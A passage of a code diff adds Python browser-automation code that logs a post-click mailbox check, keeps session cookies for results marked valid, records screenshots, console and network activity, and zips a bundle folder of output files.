+                        t("STEP", "mailbox after the click: %s (%s)" % (ok2, why2))
+                        row["clicked"] += " | mailbox after: %s" % why2
+                if status == "valid":
+                    row["cookies"] = ctx.cookies()
+            finally:
+                try:
+                    ctx.close()
+                except Exception:
+                    pass
+                try:
+                    browser.close()
+                except Exception:
+                    pass
+    except Exception as exc:
+        row["error"] = row["detail"] = "%s: %s" % (type(exc).__name__, exc)
+    finally:
+        _REC.rec = None
+        rec.click_result = row["clicked"]
+        try:
+            rec.write_all(row["status"], row["detail"])
+        except Exception:
+            pass
+        row["shots"] = rec.shots
+        row["console"] = len(rec.console)
+        row["network"] = len(rec.network)
+    return row
+
+
+def zip_bundle(folder, limit_mb=40):
+    """Every file in a bundle folder as one zip. (bytes, note)."""
+    if not folder or not os.path.isdir(folder):
+        return b"", "no bundle folder"
+    buf = io.BytesIO()
+    total = 0
+    budget = float(limit_mb) * 1024.0 * 1024.0
+    try:
+        with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+            for name in sorted(os.listdir(folder)):
+                path = os.path.join(folder, name)
+                if not os.path.isfile(path):
+                    continue
+                size = os.path.getsize(path)
+                if total + size > budget:
+                    continue
+                total += size
+                zf.write(path, name)
+    except Exception as exc:
+        return b"", "%s: %s" % (type(exc).__name__, exc)
+    return buf.getvalue(), "%d bytes" % total
